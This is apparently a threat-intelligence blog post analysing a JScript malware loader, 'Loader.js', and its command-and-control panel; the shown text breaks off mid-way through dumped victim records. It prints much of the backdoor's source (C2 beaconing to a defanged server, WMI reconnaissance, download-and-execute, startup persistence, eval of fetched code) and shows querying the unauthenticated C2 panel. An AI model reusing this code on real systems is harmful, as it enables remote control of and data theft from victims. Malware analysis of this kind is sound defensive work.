@@ -1,0 +1,586 @@
+<!DOCTYPE html><html lang="en"> <head><!-- Google tag (gtag.js) — Permanent Analytics Tag --><script async src="https://www.googletagmanager.com/gtag/js?id=G-R4V3Z8C24E"></script><script>
+      window.dataLayer = window.dataLayer || [];
+      function gtag(){dataLayer.push(arguments);}
+      gtag('js', new Date());
+      gtag('config', 'G-R4V3Z8C24E');
+    </script><meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Threat Actor: Unkown — Marco Ramilli, Ph.D.</title><link rel="icon" type="image/svg+xml" href="/favicon.svg"><meta name="description" content="Today I'd like to share a quick analysis on a quite new and unknown threat spotted in the wild. The file which grabbed my attention is called Loader.js (md5: 59a03086db5ebd33615b819a7c3546a5 ) and if you wish you can download it from Yomi. A very similar (or maybe…"><meta name="author" content="Marco Ramilli, Ph.D."><link rel="canonical" href="https://marcoramilli.com/essays/threat-actor-unkown"><meta property="og:site_name" content="Marco Ramilli — The Living Codex"><meta property="og:type" content="article"><meta property="og:title" content="Threat Actor: Unkown — Marco Ramilli, Ph.D."><meta property="og:description" content="Today I'd like to share a quick analysis on a quite new and unknown threat spotted in the wild. The file which grabbed my attention is called Loader.js (md5: 59a03086db5ebd33615b819a7c3546a5 ) and if you wish you can download it from Yomi. A very similar (or maybe…"><meta property="og:url" content="https://marcoramilli.com/essays/threat-actor-unkown"><meta property="og:image" content="https://marcoramilli.com/wp-content/uploads/2024/03/1-16.png"><meta name="twitter:card" content="summary_large_image"><meta name="twitter:creator" content="@Marco_Ramilli"><meta name="twitter:title" content="Threat Actor: Unkown — Marco Ramilli, Ph.D."><meta name="twitter:description" content="Today I'd like to share a quick analysis on a quite new and unknown threat spotted in the wild. The file which grabbed my attention is called Loader.js (md5: 59a03086db5ebd33615b819a7c3546a5 ) and if you wish you can download it from Yomi. A very similar (or maybe…"><link rel="alternate" type="application/rss+xml" title="Marco Ramilli — Essays & Monographs" href="/rss.xml"><link rel="alternate" type="text/plain" title="Marco Ramilli — LLM Citation Index" href="/llms.txt"><script type="application/ld+json">{"@context":"https://schema.org","@type":"Person","@id":"https://marcoramilli.com/#person","name":"Marco Ramilli","honorificSuffix":"Ph.D.","url":"https://marcoramilli.com","jobTitle":"Founder & Deepfake Forensics / Cybersecurity Researcher","worksFor":{"@type":"Organization","name":"identifAI","url":"https://identifai.net"},"alumniOf":[{"@type":"CollegeOrUniversity","name":"University of Bologna"},{"@type":"CollegeOrUniversity","name":"University of California, Davis"}],"knowsAbout":["Face Swapping Forensics","Deepfake Detection","AI-Generated Image Fraud","De-Generative AI","Digital Content Provenance","Malware Reverse Engineering","Cyber Threat Intelligence"],"sameAs":["https://scholar.google.com/citations?user=ZXGBsdgAAAAJ&hl=en","https://dblp.org/pid/09/2177","https://www.linkedin.com/in/marcoramilli","https://x.com/Marco_Ramilli","https://github.com/marcoramilli","https://www.ted.com/speakers/marco_ramilli","https://identifai.net"]}</script> <meta name="citation_title" content="Threat Actor: Unkown"> <meta name="citation_author" content="Marco Ramilli"> <meta name="citation_author_institution" content="identifAI"> <meta name="citation_publication_date" content="2020/11/27"> <meta name="citation_online_date" content="2020/11/27"> <meta name="citation_fulltext_html_url" content="https://marcoramilli.com/essays/threat-actor-unkown"> <meta name="citation_language" content="en"> <meta property="article:published_time" content="2020-11-27T08:00:00Z"> <meta property="article:author" content="https://marcoramilli.com/#person"> <meta property="article:section" content="Cyber Defense"> <script type="application/ld+json">{"@context":"https://schema.org","@type":["TechArticle","ScholarlyArticle"],"@id":"https://marcoramilli.com/essays/threat-actor-unkown#article","headline":"Threat Actor: Unkown","description":"Today I'd like to share a quick analysis on a quite new and unknown threat spotted in the wild. The file which grabbed my attention is called Loader.js (md5: 59a03086db5ebd33615b819a7c3546a5 ) and if you wish you can download it from Yomi. A very similar (or maybe…","url":"https://marcoramilli.com/essays/threat-actor-unkown","mainEntityOfPage":"https://marcoramilli.com/essays/threat-actor-unkown","datePublished":"2020-11-27","dateModified":"2020-11-27","inLanguage":"en","wordCount":1347,"image":"https://marcoramilli.com/wp-content/uploads/2024/03/1-16.png","articleSection":"Cyber Defense","keywords":"Cyber Defense, Marco Ramilli, identifAI, Cybersecurity, AI Forensics","author":{"@type":"Person","@id":"https://marcoramilli.com/#person","name":"Marco Ramilli","honorificSuffix":"Ph.D.","url":"https://marcoramilli.com"},"publisher":{"@type":"Person","@id":"https://marcoramilli.com/#person","name":"Marco Ramilli"}}</script> <link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500&family=Newsreader:ital,opsz,wght@0,6..72,400;0,6..72,500;1,6..72,400&family=Source+Serif+4:ital,opsz,wght@0,8..60,400;0,8..60,500;1,8..60,400&display=swap" rel="stylesheet"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/katex.min.css" crossorigin="anonymous"><link rel="stylesheet" href="/_astro/about.BEdoWkG7.css"></head> <body> <div class="wrap"> <header class="codex-top"> <div class="codex-brand"> <a href="/" class="brand-lockup"> <span class="brand-spark" aria-hidden="true">✦</span> <span class="brand-title">MARCO RAMILLI</span> </a> <span class="brand-sub">Ph.D. · Entrepreneur, Essays &amp; Research</span> </div> <nav class="codex-nav" aria-label="Primary"> <a href="/essays" class="nav-pill active">Essays</a> <a href="/notes" class="nav-pill ">Notes</a> <a href="/talks" class="nav-pill ">Talks</a> <a href="/papers" class="nav-pill ">Papers</a> <a href="/ventures" class="nav-pill ">Ventures</a> <a href="/mentions" class="nav-pill ">Mentions</a> <a href="/about" class="nav-pill ">About</a> <button type="button" class="search-trigger" id="open-search-btn" title="Search Codex (⌘K)">
+Search ⌘K
+</button> </nav> </header> <div class="sub-ledger"> <span>
+CORPUS: 766 ARTICLES (2007–2026) ·  <a href="/notes">3 TECHNICAL NOTES</a> · <a href="/talks">62 TALKS &amp; MEDIA</a> ·  37 ACADEMIC PAPERS · 361,400 WORDS ·  <a href="/mentions">1,067 PRESS CITATIONS</a>   </span> <span>
+SYNDICATION: <a href="/rss.xml">RSS</a> ·  <a href="https://www.linkedin.com/in/marcoramilli" target="_blank" rel="noopener">
+LINKEDIN (<span id="top-li-followers">20.1K</span>)
+</a> 
+·  <a href="https://x.com/Marco_Ramilli" target="_blank" rel="noopener">
+X (<span id="top-x-followers">4.43K</span>)
+</a> </span> </div> <div class="codex-grid"> <aside class="dir-col" data-pagefind-ignore> <figure class="portrait-plate"> <a href="/"> <img src="/assets/frontispiece.jpg" alt="Marco Ramilli Portrait"> </a> <figcaption class="plate-caption"> <strong>FIG. 01 · M. RAMILLI</strong> <span>CESENA · LONDON</span> </figcaption> </figure> <div class="dir-heading">I. Built &amp; Backed</div> <ul class="dir-list"> <li><a href="/ventures#identifai">identifAI</a><span>2024–</span></li> <li><a href="/ventures#digwise">Digwise Capital</a><span>VC</span></li> <li><a href="/ventures#palantir">Palantir Tech.</a><span>PLTR</span></li> <li><a href="/ventures#yoroi">Yoroi (→ Tinexta)</a><span>2015–24</span></li> <li><a href="/ventures#simplenetworks">SimpleNetworks</a><span>2009–26</span></li> </ul> <div class="dir-heading">II. Open &amp; Empirical</div> <ul class="dir-list"> <li><a href="/papers/quantifying-the-ai-technical-debt">SynthScan Data</a><span>Open</span></li> <li> <a href="/slopcodemonitor" style>
+SlopCodeMonitor
+</a> <span>Live</span> </li> <li> <a href="/vc-telemetry" style>
+VC Telemetry
+</a> <span>Live</span> </li> </ul> <div class="dir-heading"> <a href="/books" style="color: inherit;">
+III. Published Books
+</a> </div> <ul class="dir-list" style> <li> <a href="/books#security-testing-methodology" style>
+Security Testing
+</a> <span>2012</span> </li> <li> <a href="/books#electronic-voting-systems" style>
+Electronic Voting
+</a> <span>2010</span> </li> </ul>  <div class="dir-heading">IV. Codex Taxonomy</div> <ul class="dir-list" style="margin-bottom: 0;"> <li> <a href="/essays?cat=ai-provenance">AI &amp; Provenance</a> <span>41</span> </li><li> <a href="/essays?cat=cyber-defense">Cyber Defense</a> <span>476</span> </li><li> <a href="/essays?cat=malware-apt">Malware &amp; APTs</a> <span>226</span> </li><li> <a href="/essays?cat=philosophy">Philosophy &amp; Ethics</a> <span>18</span> </li><li> <a href="/essays?cat=venture">Venture &amp; Company Building</a> <span>8</span> </li> <li> <a href="/notes">Technical Notes</a> <span>3</span> </li> <li> <a href="/talks">Talks &amp; Media</a> <span>62</span> </li> <li> <a href="/papers">Academic Papers</a> <span>37</span> </li> <li> <a href="/books">Published Books</a> <span>2</span> </li> <li> <a href="/mentions">Press &amp; Mentions</a> <span>1067</span> </li> <li> <a href="/essays">Full Chronology</a> <span>766</span> </li>  </ul>  </aside> <main data-pagefind-body>   <article> <header style="border-bottom: 1px solid var(--rule); padding-bottom: 22px; margin-bottom: 28px;"> <div class="mono-meta">  <span>2020-11-27</span> <span>· CYBER DEFENSE</span>  <span>· 1,347 WORDS (6 MIN READ)</span> </div> <h1 style="font-size: 34px; font-weight: 600; line-height: 1.18; margin-bottom: 10px;"> Threat Actor: Unkown </h1>  </header> <figure style="border: 1px solid var(--rule); padding: 6px; background: #FFFFFF; margin-bottom: 26px; max-width: 68ch;"> <img src="https://marcoramilli.com/wp-content/uploads/2024/03/1-16.png" alt="Threat Actor: Unkown" loading="eager" decoding="async" onerror="this.closest('figure').style.display='none'" style="width: 100%; max-height: 410px; object-fit: contain; display: block; background: var(--box);"> </figure> <div class="prose"><p>Today I&#39;d like to share a quick analysis on a quite new and unknown threat spotted in the wild. The file which grabbed my attention is called <code>Loader.js</code> (md5: <code>59a03086db5ebd33615b819a7c3546a5</code>) and if you wish you can download it from <a href="https://yomi.yoroi.company/report/5fbb6b3f9928c63cad103938/5fbb6c208623ad3e59d2eb35/behavior">Yomi</a>. A very similar (or maybe the same) threat has been observed in the past months from the @MalwareHunterTeam which published the following Tweet about it.  Despite the nice tweet, the thread ended up without any further action or attribution (at least in my understanding).</p>
+<blockquote>
+<p>&quot;invoice_159306.js&quot;: 4b597a5984a7f80b1ea6be9968d6a800b0563df88c36e07e9b7ec3dae8627d2c
+Gate: <a href="https://softcheck3u%5B.%5Dbiz/inc/server/gate.php">https://softcheck3u[.]biz/inc/server/gate.php</a>
+Interesting...
+🤔
+Anyone knows this &quot;Loader JS&quot;?<a href="https://twitter.com/James_inthe_box?ref_src=twsrc%5Etfw">@James_inthe_box</a> <a href="https://twitter.com/JAMESWT_MHT?ref_src=twsrc%5Etfw">@JAMESWT_MHT</a> <a href="https://twitter.com/VK_Intel?ref_src=twsrc%5Etfw">@VK_Intel</a>
+cc <a href="https://twitter.com/ItsReallyNick?ref_src=twsrc%5Etfw">@ItsReallyNick</a> <a href="https://t.co/drM9FRiPeu">pic.twitter.com/drM9FRiPeu</a></p>
+<p>— MalwareHunterTeam (@malwrhunterteam) <a href="https://twitter.com/malwrhunterteam/status/1255907032944775171?ref_src=twsrc%5Etfw">April 30, 2020</a></p>
+</blockquote>
+<p>So I decided to share some little knowledge about this sample and about the infrastructure on its back-end. The purpose of my post is to take a closer look to such a threat, without pretending to attribute or to name it.</p>
+<h3 id="analysis">Analysis</h3>
+<p>The Javascript code is quite lean and it is shared in a clear text. No obfuscation techniques were involved in the current sample. The code is commented and the used syntax is punctual without contradictions during the file. Spaces, brackets, loops and variable assignments are clear, unique and always respectful of the file standards. Again no contradictions on syntax suggests the developer was an unique person which wrote the entire code without  reuse or team swapping (or at least he spent much time to unify the syntax, which usually it makes not such a sense in the offensive world). The following code is a simple snip of what I meant by lean and respectful code syntax</p>
+<pre><code>// Loader version
+var version = &quot;OLD&quot;;
+
+// Server
+var server = &quot;hxxp://93 .115. 21 .62/server/gate.php&quot;; #modified by the blog author to avoid involuntary clik
+
+// Interval between knocks in seconds
+var interval = 181;
+
+// How many times repeat failed task
+var attemptsCount = 3;
+
+// Status of running loader
+var status = &quot;Active&quot;;
+// Path for download files
+var wss = new ActiveXObject(&#39;WScript.Shell&#39;);
+var defaultPath = wss.ExpandEnvironmentStrings(&#39;%APPDATA%&#39;);
+var scriptFullPath = WScript.ScriptFullName;
+var scriptName = WScript.ScriptName;
+var fakeAutorunName = &quot;MicrosoftOneDrive&quot;;
+var shellObj = WScript.createObject(&quot;WScript.Shell&quot;);
+
+// Connecting JSON module
+ImportJSON();
+
+// Collecting PC information
+var clientInfo = GetClientInfo();
+
+// Adding script to autorun
+
+// Starting loader
+while (status == &quot;Active&quot;) {
+    DoTasks(SendClientInfo());
+    WScript.sleep(interval * 1000);
+    DoTasks(SendKnock());
+}
+</code></pre>
+<p>Initial section of the analyzed source code</p>
+<p>The Javascript is made for acting in a Microsoft Windows environment, indeed it use classic execution techniques such as <code>ActiveXObjec</code>t running <code>WScript.Shell</code> against the victim system. The script per-se does not present innovative ways to execute code on machine and it looks like a quite simple but still effective software.</p>
+<h3 id="main-loop">Main loop</h3>
+<p>The <code>Javascript</code> has a main loop to guarantee the correct execution. It is really straight forward by meaning it sends client information to command and control, it sleeps some seconds and finally it performs some tasks coming back from C2.</p>
+<pre><code>while (status == &quot;Active&quot;) {
+ DoTasks(SendClientInfo());
+ WScript.sleep(interval * 1000);
+ DoTasks(SendKnock());
+}
+</code></pre>
+<p>Loader.js Main Loop</p>
+<p>Both of the functions <code>SendClientInfo()</code> and <code>SendKnock()</code> have same styles. For example  both of them instantiate a <code>response</code> variable which is returned and interpreted by <code>DoTasks</code> function.</p>
+<pre><code>function SendClientInfo() {
+    var response;
+    try {
+        var WinHttpReq = new ActiveXObject(&quot;WinHttp.WinHttpRequest.5.1&quot;);
+        var temp = WinHttpReq.Open(&quot;POST&quot;, server, false);
+        WinHttpReq.SetRequestHeader(&quot;Content-Type&quot;, &quot;application/json&quot;);
+        WinHttpReq.SetRequestHeader(&quot;mode&quot;, &quot;info&quot;);
+        WinHttpReq.SetRequestHeader(&quot;uuid&quot;, clientInfo[&quot;uuid&quot;]);
+        WinHttpReq.SetRequestHeader(&quot;version&quot;, version);
+        WinHttpReq.Send(JSON.stringify(clientInfo));
+        WinHttpReq.WaitForResponse();
+        response = WinHttpReq.ResponseText;
+    } catch (objError) {
+        response = objError + &quot;n&quot;
+        response += &quot;WinHTTP returned error: &quot; + 
+            (objError.number &amp; 0xFFFF).toString() + &quot;nn&quot;;
+        response += objError.description;
+    }
+    return response;
+}
+
+function SendKnock() {
+    var response;
+    try {
+        var WinHttpReq = new ActiveXObject(&quot;WinHttp.WinHttpRequest.5.1&quot;);
+        var temp = WinHttpReq.Open(&quot;POST&quot;, server, false);
+        WinHttpReq.SetRequestHeader(&quot;Accept&quot;, &quot;application/json&quot;);
+        WinHttpReq.SetRequestHeader(&quot;mode&quot;, &quot;knock&quot;);
+        WinHttpReq.SetRequestHeader(&quot;uuid&quot;, clientInfo[&quot;uuid&quot;]);
+        WinHttpReq.SetRequestHeader(&quot;version&quot;, version);
+        WinHttpReq.Send();
+        WinHttpReq.WaitForResponse();
+        response = WinHttpReq.ResponseText;
+    } catch (objError) {
+        response = objError + &quot;n&quot;
+        response += &quot;WinHTTP returned error: &quot; + 
+            (objError.number &amp; 0xFFFF).toString() + &quot;nn&quot;;
+        response += objError.description;
+    }
+    return response;
+}
+</code></pre>
+<p>Very Clear Style, it looks like the TA won&#39;t use false flags at all or messing around different code styles to emulate code reuse. The entire code looks like be a brand new code base, developed from scratch since no matches have been found.</p>
+<h3 id="c2-communication">C2 Communication</h3>
+<p>The command and control communication is made by the polling loop. The main loop periodically sends to C2 the client information and later it  &quot;knocks&quot; to the server which sets up a response piggybacking a specific task to be performed on the victim. The following <code>switch</code> selector performs a simple -- but still effective -- backdoor, executing tasks on victims. The framework presents drop and execute capabilities, execution capabilities, assigned task monitoring and kill capabilities for blocking running taks.</p>
+<pre><code>       while ( (attempts &gt; 0) &amp;&amp; (result != &#39;True&#39;) ) {
+            switch (tasks[task][&quot;type&quot;]) {
+                case &quot;Download &amp; Execute&quot;:
+                    result = DownloadAndExecute(tasks[task][&quot;content&quot;]);
+                    if (result == &#39;False&#39;)
+                        details = &quot;Error: download or executing file failed&quot;;
+                    break;
+                case &quot;Execute&quot;:
+                    result = Execute(tasks[task][&quot;content&quot;]);
+                    if (result == &#39;False&#39;)
+                        details = &quot;Error: executing file failed&quot;;
+                    break;
+                case &quot;Terminate&quot;:
+                    status = &quot;Stopped&quot;;
+                    result = &#39;True&#39;;
+                    break;
+                default:
+                    result = &#39;False&#39;;
+                    details = &quot;Error: unknown task type&quot;;
+                    break;
+            }
+            if (result == &#39;False&#39;)
+                attempts--;
+            else
+                details = &quot;Success&quot;;
+            SendTaskResult(tasks[task][&quot;id&quot;], result, details);
+        }
+</code></pre>
+<p>Switch on <code>task</code> <code>type</code> to perform actions on vitims</p>
+<p>The most interesting functions (at least in my personal point of view) are the following ones: <code>Download &amp; Execute</code> and  <code>Execute</code>. The first one is used to spread other post exploitation frameworks to gain a more sophisticated control on the machine; for example a remote shell or a direct RDP connection. The second selector (<code>Execute</code>) is used to merely  execute pure commands on the victim, it could be very useful to make some manual lateral movements or specific researches on the infected machine</p>
+<p>Interesting to see that the <code>switch</code> function is protected against exceptions but the developer decided to not manage exceptions at all. For example taking a look to the following raw</p>
+<p><code>result = DownloadAndExecute(tasks[task][&quot;content&quot;]);</code></p>
+<p>it&#39;s clear that the malware developer assumes that <code>content</code> exists in the <code>tasks[task]</code> section. Indeed if it does not exist an exception is raised but none is managing it. This is another distinctive decision made by the malware developer, which could be useful to attribution.</p>
+<p>But one of the most interesting piece of software is in the way the developer (ab)use the WMI to extract information from local environment. In specific case we see <strong>UUID extraction</strong></p>
+<pre><code>   // Retrieve UUID
+    try {
+        var wmi = GetObject(&quot;winmgmts:{impersonationLevel=impersonate}!\\.\root\cimv2&quot;);
+        for ( var i=new Enumerator(wmi.ExecQuery(&quot;SELECT * FROM Win32_ComputerSystemProduct&quot;))
+; !i.atEnd(); i.moveNext() )
+        initInfo[&quot;uuid&quot;] = i.item().UUID;
+    } catch (err) {
+        initInfo[&quot;uuid&quot;] = &#39;N/A&#39;;
+    }
+</code></pre>
+<p><strong>IP extraction</strong>, this time basing on ipinfo.io</p>
+<pre><code> // Retrieve client IP
+    try {
+        var ipReq = new ActiveXObject(&quot;WinHttp.WinHttpRequest.5.1&quot;);
+        ipReq.Open(&quot;GET&quot;, &quot;https://ipinfo.io/ip&quot;, false);
+        ipReq.Send();
+        ipReq.WaitForResponse();
+        ipRes = ipReq.ResponseText;
+        initInfo[&quot;ip&quot;] = ipRes.replace(/^s+|s+$/g, &#39;&#39;);
+    } catch (err) {
+        initInfo[&quot;ip&quot;] = &#39;N/A&#39;;
+    }
+    
+</code></pre>
+<p><strong>Country Extraction</strong> (based on IP)</p>
+<pre><code>    // Retrieve country
+    try {
+        var countryReq = new ActiveXObject(&quot;WinHttp.WinHttpRequest.5.1&quot;);
+        countryReq.Open(&quot;GET&quot;, &quot;https://ipinfo.io/country&quot;, false);
+        countryReq.Send();
+        countryReq.WaitForResponse();
+        countryRes = countryReq.ResponseText;
+        initInfo[&quot;location&quot;] = countryRes.replace(/^s+|s+$/g, &#39;&#39;);  
+    } catch (err) {
+        initInfo[&quot;location&quot;] = &#39;N/A&#39;;
+    }
+</code></pre>
+<p><strong>OS Name</strong> <strong>Extraction</strong></p>
+<pre><code> // Retrieve OS name
+    try {
+        for ( var i=new Enumerator(wmi.ExecQuery(&quot;SELECT * FROM Win32_OperatingSystem&quot;)); !i.a
+tEnd(); i.moveNext() )
+        initInfo[&quot;os&quot;] = i.item().Caption;
+    } catch (err) {
+        initInfo[&quot;os&quot;] = &#39;N/A&#39;;
+    }
+</code></pre>
+<p><strong>User Name</strong> <strong>and his Role</strong> <strong>Extraction</strong></p>
+<pre><code>// Retrieve User name
+    try {
+        var shellObj = new ActiveXObject(&quot;WScript.Shell&quot;);
+        var netObj = new ActiveXObject(&quot;WScript.Network&quot;);
+        initInfo[&quot;user&quot;] = netObj.ComputerName + &#39;/&#39; + shellObj.ExpandEnvironmentStrings(&quot;%USERNAME%&quot;);
+    } catch (err) {
+        initInfo[&quot;user&quot;] = &#39;N/A&#39;;
+    }
+
+    // Retrieve user role
+    try {
+        initInfo[&quot;role&quot;] = &quot;User&quot;;
+        var groupObj = GetObject(&quot;WinNT://&quot; + netObj.UserDomain + &quot;/&quot; + shellObj.ExpandEnvironmentStrings(&quot;%USERNAME%&quot;))
+        for (propObj in groupObj.Members)
+            if (propObj.Name == &quot;Administrators&quot;)
+                initInfo[&quot;role&quot;] = &quot;Admin&quot;;
+    } catch (err) {
+        initInfo[&quot;role&quot;] = &#39;N/A&#39;;
+    }
+</code></pre>
+<p><strong>Antivirus installed Software</strong> <strong>Extraction</strong></p>
+<pre><code>// Retrieve antivirus info
+    try {
+        var wmiAV = GetObject(&quot;winmgmts:root\SecurityCenter2&quot;);
+        for ( var i=new Enumerator(wmiAV.ExecQuery(&quot;SELECT * FROM AntivirusProduct&quot;)); !i.atEnd(); i.moveNext() )
+            if (!initInfo[&quot;antivirus&quot;])
+                initInfo[&quot;antivirus&quot;] = i.item().displayName;     
+    } catch (err) {
+        initInfo[&quot;antivirus&quot;] = &#39;N/A&#39;;
+    }
+</code></pre>
+<p><strong>CPU, GPU, RAM and Total Storage</strong></p>
+<pre><code>    // Retrieve CPU name
+    try {
+        for ( var i=new Enumerator(wmi.ExecQuery(&quot;SELECT * FROM Win32_Processor&quot;)); !i.atEnd()
+; i.moveNext() )
+            initInfo[&quot;cpu&quot;] = i.item().Name;
+    } catch (err) {
+        initInfo[&quot;cpu&quot;] = &#39;N/A&#39;;
+    }
+
+    // Retrieve GPU name
+    try {
+        for ( var i=new Enumerator(wmi.ExecQuery(&quot;SELECT * FROM Win32_VideoController&quot;)); !i.a
+tEnd(); i.moveNext() )
+            initInfo[&quot;gpu&quot;] = i.item().Name;
+    } catch (err) {
+        initInfo[&quot;gpu&quot;] = &#39;N/A&#39;;
+    }
+
+    // Retrieve RAM
+    try {
+        var ramObj = WScript.CreateObject(&quot;Shell.Application&quot;);
+        initInfo[&quot;ram&quot;] = Math.round(ramObj.GetSystemInformation(&quot;PhysicalMemoryInstalled&quot;) / 
+1048576) + &#39; MB&#39;;
+    } catch (err) {
+        initInfo[&quot;ram&quot;] = &#39;N/A&#39;;
+    }
+    
+    // Retrieve total storage space
+    try {
+        var available = 0;
+        var total = 0;
+        for ( var i=new Enumerator(wmi.ExecQuery(&quot;SELECT * FROM Win32_LogicalDisk&quot;)); !i.atEnd(); i.moveNext() ) {
+            if (i.item().Size != null) {
+                available += (i.item().FreeSpace / 1024 / 1024 / 1024);
+                total += (i.item().Size / 1024 / 1024 / 1024);
+            }
+        }
+        initInfo[&quot;storage&quot;] = Math.round(available) + &#39; / &#39; + Math.round(total) + &#39; GB&#39;;
+    } catch (err) {
+        initInfo[&quot;storage&quot;] = &#39;0 / 0 GB&#39;;
+    }
+</code></pre>
+<p>Finally the attacker uses a <code>net view</code> to check if there are more PC on the network. If the function gets back some results, the attacker might decide to perform some manual lateral movements by introducing (through the download and execute command) a new Post exploitation framework.</p>
+<h3 id="persistence">Persistence</h3>
+<p>The framework persistence and installation is performed by a simple entry in the <code>autorun</code> regkey as performed by the following function</p>
+<pre><code>function AddToAutorun() {
+    try {
+        startupPath = defaultPath + &#39;\Microsoft\Windows\Start Menu\Programs\Startup\&#39;;
+        fsObj = WScript.CreateObject(&#39;Scripting.FileSystemObject&#39;);   
+        fsObj.CopyFile(scriptFullPath, startupPath);
+    } catch (err) { return; }
+}
+</code></pre>
+<p>AutoRun And Persistence</p>
+<p>The <code>defaultPath</code> variable is previously set to <code>wss.ExpandEnvironmentStrings(&#39;%APPDATA%&#39;);</code> so that the javascript is stored in the classic <code>%APPDATA%</code> folder which has the right user permissions and it gets executed on startup by the <code>autorun</code> registration.</p>
+<h3 id="external-resources">External Resources</h3>
+<p>Another interesting point is in the way the attacker loads the external resources. In this script the developer uses the <code>ImportJSON()</code> which grabs the needed library online and then executes it through <code>eval()</code> statement. Again for the second time the attacker assumes that the library is reachable by the target PC, so the victim shall be placed in an environment where githubusercontent.com is not restricted. A simple way to block the execution of this loader in a wide infection scenario it would be to block the download of the json2.js library by filtering out the following url: <code>https://raw.githubusercontent.com/douglascrockford/JSON-js/master/json2.js</code></p>
+<pre><code>function ImportJSON() {
+    var xObj = WSH.CreateObject(&#39;Microsoft.XMLHTTP&#39;),
+    fso = WSH.CreateObject(&#39;Scripting.FileSystemObject&#39;),
+    temp = WSH.CreateObject(&#39;WScript.Shell&#39;).Environment(&#39;Process&#39;)(&#39;temp&#39;),
+    j2lib = &#39;https://raw.githubusercontent.com/douglascrockford/JSON-js/master/json2.js&#39;
+
+    if (fso.FileExists(temp + &#39;\json2.js&#39;)) {
+        j2lib = fso.OpenTextFile(temp + &#39;\json2.js&#39;, 1);
+        eval(j2lib.ReadAll());
+        j2lib.Close();
+    }
+    else {
+        with (xObj) {
+            open(&quot;GET&quot;, j2lib, true);
+            setRequestHeader(&#39;User-Agent&#39;, &#39;XMLHTTP/1.0&#39;);
+            send(&#39;&#39;);
+        }
+
+        while (xObj.readyState != 4) WSH.Sleep(50);
+        eval(xObj.responseText);
+        j2lib = fso.CreateTextFile(temp + &#39;\json2.js&#39;, true);
+        j2lib.Write(xObj.responseText);
+        j2lib.Close();
+    }
+}
+</code></pre>
+<h3 id="command-and-control-web-panel">Command And Control Web Panel</h3>
+<p>By taking a closer look to the Command and Control server, available at the following address: <code>&quot;hxxp://93 .115. 21 .62/server/</code> ,we might see the attacker let the directory named <code>server</code> free to list its content. We can now enumerate the entire directory making some guess on how the Command and Control web panel would work.</p>
+<p><img loading="lazy" decoding="async" onerror="this.style.display='none'" src="https://marcoramilli.com/wp-content/uploads/2024/03/1-16-608x1024.png" alt="">
+<em>C2 Server listing folder</em></p>
+<p>Fortunately it looks like the panel does not check the login session correctly letting me free to query the single <code>.php</code> files even without any real credential. For example performing a simple <code>HTTP</code> <code>GET</code> request to the <code>drawAntivirusesChart.php</code>  we get the following result.</p>
+<pre><code>{
+  &quot;data&quot;: [
+    {
+      &quot;name&quot;: &quot;AhnLab V3 Lite&quot;,
+      &quot;count&quot;: 1
+    },
+    {
+      &quot;name&quot;: &quot;Windows Defender&quot;,
+      &quot;count&quot;: 3
+    },
+    {
+      &quot;name&quot;: &quot;Quick Heal Internet Security&quot;,
+      &quot;count&quot;: 1
+    },
+    {
+      &quot;name&quot;: &quot;N\/A&quot;,
+      &quot;count&quot;: 1
+    },
+    {
+      &quot;name&quot;: &quot;SecureAPlus Antivirus&quot;,
+      &quot;count&quot;: 1
+    },
+    {
+      &quot;name&quot;: &quot;Emsisoft Anti-Malware&quot;,
+      &quot;count&quot;: 1
+    },
+    {
+      &quot;name&quot;: &quot;Webroot SecureAnywhere&quot;,
+      &quot;count&quot;: 1
+    }
+  ]
+}
+</code></pre>
+<p>So we are able to query the C2 and getting back results in order to estimate how wide is the current attack surface and how is the current victimology. So let&#39;s start on understanding the attack range. It looks like the file <code>printSummaryOverview.php</code> would definitely help us in having a quick overview. So let&#39;s query it and see how big the infection looks like.</p>
+<pre><code>{&quot;online&quot;:0,&quot;onlineToday&quot;:4,&quot;onlineWeek&quot;:9,&quot;onlineMonth&quot;:9,&quot;newToday&quot;:4,&quot;newWeek&quot;:9,&quot;newMonth&quot;:9,&quot;dead&quot;:0}
+</code></pre>
+<p>We have actually a super small set of victims, maybe because they have been selected or maybe because it is an early stage threat (I would bet on the second hypothesis). By querying the <code>printTopCountries.php</code>  I would expect to see target areas, indeed if you remember the Loader.js it checks from ipinfo the target country and location.</p>
+<pre><code>{&quot;data&quot;:[[&quot;IN&quot;,2],[&quot;RU&quot;,1],[&quot;DE&quot;,3],[&quot;ES&quot;,1],[&quot;AZ&quot;,2]]}
+</code></pre>
+<p>Sweet ! Now, what if we can query, in the same way, the endpoint named <code>printClients.php</code> ? Will it be a kind of <code>database dump</code> with the entire victimology ? Yes it is !</p>
+<pre><code>{
+  &quot;draw&quot;: 0,
+  &quot;recordsTotal&quot;: 9,
+  &quot;recordsFiltered&quot;: 9,
+  &quot;data&quot;: [
+    {
+      &quot;id&quot;: &quot;2&quot;,
+      &quot;uuid&quot;: &quot;18D68C6D-OMISSIS by Author&quot;,
+      &quot;ip&quot;: &quot;115.69.OMISSIS by Author&quot;,
+      &quot;location&quot;: &quot;IN&quot;,
+      &quot;os&quot;: &quot;Microsoft Windows 8.1 Enterprise Evaluation&quot;,
+      &quot;user&quot;: &quot;IE11W OMISSIS by Author/IEUser&quot;,
+      &quot;role&quot;: &quot;N\/A&quot;,
+      &quot;antivirus&quot;: &quot;AhnLab V3 Lite&quot;,
+      &quot;cpu&quot;: &quot;AMD A6-6310 APU with AMD Radeon R4 Graphics &quot;,
+      &quot;ram&quot;: &quot;4096 MB&quot;,
+      &quot;storage&quot;: &quot;312 \/ 465 GB&quot;,
+      &quot;network&quot;: &quot;0&quot;,
+      &quot;added&quot;: &quot;2020-11-21 17:50:58&quot;,
+      &quot;seen&quot;: &quot;2020-11-21 18:05:48&quot;,
+      &quot;version&quot;: &quot;OLD&quot;
+    },
+    {
+      &quot;id&quot;: &quot;3&quot;,
+      &quot;uuid&quot;: &quot;032E02B4-OMISSIS by Author&quot;,
+      &quot;ip&quot;: &quot;185.107.1OMISSIS by Author&quot;,
+      &quot;location&quot;: &quot;RU&quot;,
+      &quot;os&quot;: &quot;\u041c\u0430\u0439\u043a\u0440\u043e\u0441\u043e\u0444\u0442 Windows 10 Pro&quot;,
+      &quot;user&quot;: &quot;DESK OMISSIS by Author H5\/Admin&quot;,
+      &quot;role&quot;: &quot;User&quot;,
